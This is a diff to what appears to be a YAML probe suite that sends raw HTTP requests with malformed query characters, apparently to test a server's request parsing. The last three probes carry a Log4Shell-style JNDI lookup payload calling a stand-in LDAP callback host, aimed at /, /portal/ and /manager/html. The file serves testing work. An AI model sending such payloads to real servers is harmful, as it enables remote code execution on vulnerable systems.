@@ -349,3 +349,93 @@ probes:
     steps:
       - send: 'GET /\rindex HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
       - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-refused-quote
+    description: "A raw \" in the query"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /?a="b HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-refused-lt
+    description: "A raw < in the query"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /?a=<b HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-refused-gt
+    description: "A raw > in the query"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /?a=>b HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-refused-bracket-open
+    description: "A raw [ in the query"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /?a=[b HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-refused-bracket-close
+    description: "A raw ] in the query"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /?a=]b HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-refused-brace-open
+    description: "A raw { in the query"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /?a={b HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-refused-brace-close
+    description: "A raw } in the query"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /?a=}b HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-refused-pipe
+    description: "A raw | in the query"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /?a=|b HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-refused-caret
+    description: "A raw ^ in the query"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /?a=^b HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-refused-backtick
+    description: "A raw ` in the query"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /?a=`b HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-refused-backslash
+    description: "A raw \\ in the query"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /?a=\\b HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-refused-hash
+    description: "A raw # in the query"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /?a=#b HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-jndi-root
+    description: "A raw JNDI lookup in a query of /"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /?x=${jndi:ldap://callback.invalid/a} HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-jndi-portal-slash
+    description: "A raw JNDI lookup in a query of /portal/"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /portal/?x=${jndi:ldap://callback.invalid/a} HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
+  - id: query-jndi-manager-html
+    description: "A raw JNDI lookup in a query of /manager/html"
+    tags: [malformed, query]
+    steps:
+      - send: 'GET /manager/html?x=${jndi:ldap://callback.invalid/a} HTTP/1.1\r\nHost: {{target.host}}\r\nConnection: close\r\n\r\n'
+      - recv: { until: "close", timeout_ms: 10000 }
